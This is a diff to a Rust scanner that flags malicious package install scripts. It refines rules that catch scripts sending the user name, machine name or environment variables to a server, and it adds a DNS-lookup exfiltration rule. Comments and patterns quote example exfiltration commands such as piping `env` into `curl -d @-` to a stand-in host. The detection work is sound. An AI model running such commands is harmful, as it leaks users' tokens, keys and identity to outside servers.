@@ -302,7 +302,7 @@ fn check_embedded(line: &str, n: usize) -> impl Iterator<Item = Hit> + '_ {
     if line.len() < 4000 && line.to_ascii_lowercase().contains("powershell") {
         cmds.push(cmds.iter().skip(1).step_by(2).map(|s| format!("{s} ")).collect());
     }
-    cmds.into_iter().filter(|s| s.len() > 8).flat_map(move |s| check_command(&s, n)).filter(|h| matches!(h.rule, "install-pipe-to-shell" | "install-hidden-code" | "install-identity-egress")).take(1)
+    cmds.into_iter().filter(|s| s.len() > 8).flat_map(move |s| check_command(&s, n)).filter(|h| matches!(h.rule, "install-pipe-to-shell" | "install-hidden-code" | "install-identity-egress" | "install-env-egress")).take(1)
 }
 
 fn check_command_at(cmd: &str, line: usize, depth: usize) -> Vec<Hit> {
@@ -330,8 +330,8 @@ fn check_command_at(cmd: &str, line: usize, depth: usize) -> Vec<Hit> {
     if fetcher && (low.contains("eval \"$(") || low.contains("eval $(") || low.contains("eval `")) {
         out.push(hit(Sev::High, line, "install-pipe-to-shell", "install script evals the output of a download".into(), "inspect the package; do not install it unless you can read what it fetches"));
     }
-    if depth == 0 && sends_identity(&low) {
-        out.push(identity_hit(line));
+    if depth == 0 {
+        out.extend(sends_identity(&low, line));
     }
     // `node -e "eval(atob('...'))"`
     if depth == 0 && !out.iter().any(|h| h.rule == "install-hidden-code") {
@@ -425,28 +425,39 @@ fn packs_environment(low: &str) -> bool {
     low.contains("json.stringify(") && whole("process.env") || low.contains("json.dumps(") && whole("os.environ")
 }
 
-/// Commands that print who and where this computer is.
-const WHO: &[&str] = &["whoami", "hostname", "id", "env", "printenv"];
-
 fn identity_hit(n: usize) -> Hit {
-    hit(Sev::High, n, "install-identity-egress", "install script sends details of this computer (user name, machine name or settings) to a server".into(), "this is how a trial attack reports back; do not install it")
+    hit(Sev::High, n, "install-identity-egress", "install script sends your user name or machine name to a server".into(), "this is how a trial attack reports back; do not install it")
+}
+
+fn env_hit(n: usize) -> Hit {
+    hit(Sev::High, n, "install-env-egress", "install script packs up all environment variables and also makes network calls".into(), "they often hold tokens and keys; do not install; if you already did, rotate them")
 }
 
 /// `curl x.com/$(whoami)`, ``nslookup `hostname`.x.com``, `env | curl -d @- x.com`; not `curl x.com/a-$(uname -s).tgz`.
-fn sends_identity(low: &str) -> bool {
-    let word = |s: &str| s.split(|c: char| !(c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.' | '/'))).next().is_some_and(|w| WHO.contains(&program(w)));
+fn sends_identity(low: &str, n: usize) -> Option<Hit> {
+    // the finding for a command that prints who this computer is; `printenv TOKEN` and `env A=1 make` print something else
+    let prints = |s: &str| {
+        let s = s.trim_start_matches([' ', '(', '"', '\'']);
+        let end = s.find(|c: char| !(c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.' | '/'))).unwrap_or(s.len());
+        match program(&s[..end]) {
+            "whoami" | "hostname" | "id" => Some(identity_hit(n)),
+            "env" | "printenv" => (!s[end..].trim_start().starts_with(|c: char| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '$' | '"' | '\''))).then(|| env_hit(n)),
+            _ => None,
+        }
+    };
     // unlike segments(), this keeps $( ), quotes and the & of a URL together with their command
-    low.replace("&&", ";").replace("||", ";").replace(" & ", ";").split([';', '\n']).any(|pipeline| {
-        let mut who_piped = false;
-        pipeline.split('|').any(|cmd| {
+    low.replace("&&", ";").replace("||", ";").replace(" & ", ";").split([';', '\n']).find_map(|pipeline| {
+        let mut piped = None;
+        pipeline.split('|').find_map(|cmd| {
             let cmd = cmd.trim_start_matches([' ', '(', '"', '\'']);
             let (w, args) = cmd.split_once(' ').unwrap_or((cmd, ""));
-            let sends = matches!(program(w), "curl" | "wget" | "nslookup" | "dig" | "host" | "ping")
-                && (["$(", "`"].iter().any(|o| args.match_indices(o).any(|(k, _)| word(args[k + o.len()..].trim_start())))
-                    || ["%username%", "%computername%"].iter().any(|v| args.contains(v))
-                    || who_piped && args.contains("@-"));
-            who_piped |= word(cmd);
-            sends
+            if !matches!(program(w), "curl" | "wget" | "nslookup" | "dig" | "host" | "ping") {
+                piped = piped.take().or_else(|| prints(cmd));
+                return None;
+            }
+            ["$(", "`"].iter().find_map(|o| args.match_indices(o).find_map(|(k, _)| prints(&args[k + o.len()..])))
+                .or_else(|| ["%username%", "%computername%"].iter().any(|v| args.contains(v)).then(|| identity_hit(n)))
+                .or_else(|| piped.take().filter(|_| args.contains("@-")))
         })
     })
 }
@@ -670,12 +681,12 @@ pub fn check_script_text(text: &str) -> Vec<Hit> {
         out.push(hit(Sev::High, value_line, "install-runs-download", "install script makes network calls and runs text as code (eval, new Function, vm)".into(), "the code it runs can change after you install; do not install it unless you can read what it fetches"));
     }
     if dns_line > 0 && reads_id {
-        out.push(identity_hit(dns_line));
+        out.push(hit(Sev::High, dns_line, "install-dns-egress", "install script puts data into the name of a DNS lookup, which sends it out unnoticed".into(), "honest packages look up fixed names; do not install it"));
     } else if user_line > 0 && host_line > 0 && has_net {
         out.push(hit(Sev::Medium, user_line, "install-identity-egress", "install script reads the user name and the machine name and also makes network calls".into(), "usage statistics do this, and so does a trial attack; read what it sends"));
     }
-    if env_line > 0 && has_net {
-        out.push(hit(Sev::High, env_line, "install-env-egress", "install script packs up all environment variables and also makes network calls".into(), "they often hold tokens and keys; do not install; if you already did, rotate them"));
+    if env_line > 0 && has_net && !out.iter().any(|h| h.rule == "install-env-egress") {
+        out.push(env_hit(env_line));
     }
     if cred_line > 0 && has_net {
         out.push(hit(Sev::High, cred_line, "install-credential-egress", "install script references a credential file (ssh/aws/gh/agent login) and also makes network calls".into(), "do not install; if already installed, rotate those credentials"));
